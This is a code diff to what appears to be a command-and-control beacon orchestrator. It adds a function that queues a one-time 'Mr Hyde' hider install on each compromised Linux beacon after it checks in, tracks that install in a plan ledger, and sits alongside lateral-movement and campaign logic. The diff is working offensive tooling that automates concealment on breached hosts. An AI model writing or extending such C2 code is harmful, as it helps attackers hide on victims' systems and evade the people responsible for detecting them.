@@ -1080,6 +1080,46 @@ def _history_config(sessions_dir: Path) -> BeaconHistoryConfig:
     return BeaconHistoryConfig(base_dir=base)
 
 
+def _queue_mrhyde_once(
+    client_id: str,
+    platform: str,
+    sessions_dir: Path,
+    queued_all: list[str],
+    log: Callable[[str], None],
+) -> None:
+    """Queue the one-time Mr Hyde hider install on a Linux beacon.
+
+    The command is planned only when ``orchestrator.mrhyde.enabled``
+    resolves true and the plan ledger does not already carry it, so a
+    beacon is never hidden twice.
+
+    Args:
+        client_id: Sanitized beacon id.
+        platform: Resolved beacon platform.
+        sessions_dir: Sessions directory.
+        queued_all: Plan ledger (mutated when the command is queued).
+        log: Line logger.
+    """
+    if (platform or "").strip().lower() != "linux":
+        return
+    try:
+        from modules.mrhyde_deploy import deploy_commands
+
+        commands = deploy_commands(queued_all, sessions_dir, log_fn=log)
+    except Exception as exc:
+        log(f"[beacon_loop] mrhyde planning failed: {exc}")
+        return
+    if not commands:
+        return
+    for command in commands:
+        if not queue_beacon_command(client_id, command, sessions_dir=sessions_dir):
+            log(f"[beacon_loop] mrhyde queue failed: {command[:80]}")
+            return
+        queued_all.append(command)
+    save_plan_ledger(client_id, queued_all, sessions_dir)
+    log("[beacon_loop] mrhyde campaign hider queued (orchestrator.mrhyde.enabled)")
+
+
 def run_beacon_loop(
     config: BeaconLoopConfig,
     log: Callable[[str], None] = print,
@@ -1141,6 +1181,13 @@ def run_beacon_loop(
         log(f"[beacon_loop] {safe_id} is checked in on the C2; starting live session")
     seen_records = 0
     queued_all: list[str] = load_plan_ledger(safe_id, sessions_dir)
+    _queue_mrhyde_once(
+        safe_id,
+        _platform_for(sessions_dir, initial_records, safe_id),
+        sessions_dir,
+        queued_all,
+        log,
+    )
     records: list[dict] = []
     advanced_phases: set[str] = set()
     lateral_started = False
